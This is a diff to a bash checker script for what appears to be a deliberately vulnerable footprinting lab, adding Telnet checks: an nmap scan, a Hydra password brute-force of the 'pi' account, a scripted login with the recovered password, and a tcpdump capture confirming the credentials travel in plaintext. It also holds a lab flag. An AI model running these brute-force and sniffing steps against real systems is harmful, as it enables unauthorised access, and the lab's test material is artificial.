@@ -656,6 +656,44 @@ if PGPASSWORD=password psql -h "$HOST" -U finance_ro -d footprinting -Atqc "INSE
 fi
 echo "PASS PostgreSQL: recovered finance_ro reads private archive and cannot write"
 
+telnet_scan="$(nmap -Pn -n -sV --version-light -p 23 "$HOST")"
+grep -Eq '23/tcp[[:space:]]+open[[:space:]]+telnet' <<<"$telnet_scan"
+echo "PASS Telnet: Nmap service identification"
+
+telnet_negotiation="$(timeout 3 nc -w 2 "$HOST" 23 2>/dev/null | od -An -tx1 || true)"
+if ! grep -Eiq 'ff (fb|fd|fc|fe) [0-9a-f]{2}' <<<"$telnet_negotiation"; then
+  printf 'Telnet IAC option negotiation was not observed. Bytes:\\n%s\\n' "$telnet_negotiation" >&2
+  exit 1
+fi
+echo "PASS Telnet: IAC option negotiation observed on the wire"
+
+hydra -I -f -t 1 -W 2 -l pi -P /usr/local/share/footprinting-telnet-wordlist.txt "telnet://${HOST}" -o "$tmp/telnet-hydra.txt" >/dev/null 2>&1 || true
+if ! grep -Eiq 'login:[[:space:]]*pi[[:space:]]+password:[[:space:]]*1234567' "$tmp/telnet-hydra.txt"; then
+  printf 'Hydra did not recover the expected Telnet account. Output:\\n%s\\n' "$(cat "$tmp/telnet-hydra.txt" 2>/dev/null || true)" >&2
+  exit 1
+fi
+echo "PASS Telnet: bounded Hydra password audit"
+
+telnet_failed_login="$(HOST="$HOST" expect <<'EOF'
+set timeout 8
+log_user 1
+spawn telnet $env(HOST) 23
+expect "login:"
+send "pi\r"
+expect "Password:"
+send "wrong-password\r"
+expect -re {Login incorrect}
+send_user "\nAUTH_REJECTED\n"
+send "\003"
+expect eof
+EOF
+)"
+grep -Fq 'Login incorrect' <<<"$telnet_failed_login"
+echo "PASS Telnet: invalid password rejected by the login service"
+
+tcpdump -i eth0 -nn -s0 -w "$tmp/telnet.pcap" "host $HOST and tcp port 23" >/dev/null 2>&1 &
+telnet_capture_pid=$!
+sleep 1
 telnet_output="$(HOST="$HOST" expect <<'EOF'
 set timeout 8
 log_user 1
@@ -667,12 +705,20 @@ send "1234567\r"
 expect -re {\$ }
 send "cat telnet-note.txt\r"
 expect -re {TTP\{footprinting_telnet_4f82b9\}}
+send "printf 'FILE_MODE='; stat -c '%a' telnet-note.txt; printf 'HOME_MODE='; stat -c '%a' .; test -r telnet-note.txt; ! test -w telnet-note.txt; ! test -w .\r"
+expect "FILE_MODE=440"
+expect "HOME_MODE=750"
 send "exit\r"
 expect eof
 EOF
 )"
+kill -INT "$telnet_capture_pid" 2>/dev/null || true
+wait "$telnet_capture_pid" 2>/dev/null || true
 grep -Fq "$TELNET_FLAG" <<<"$telnet_output"
-echo "PASS Telnet: plaintext login and remote file access"
+tcpdump -nn -A -r "$tmp/telnet.pcap" > "$tmp/telnet-capture.txt" 2>/dev/null
+grep -Fq '1234567' "$tmp/telnet-capture.txt"
+grep -Fq 'pi' "$tmp/telnet-capture.txt"
+echo "PASS Telnet: plaintext credentials captured; authenticated read-only file access"
 
 rsh_output="$(rsh-redone-rsh -l support "$HOST" 'cat rsh-note.txt')"
 grep -Fxq "RSH trust marker: $RSH_FLAG" <<<"$rsh_output"
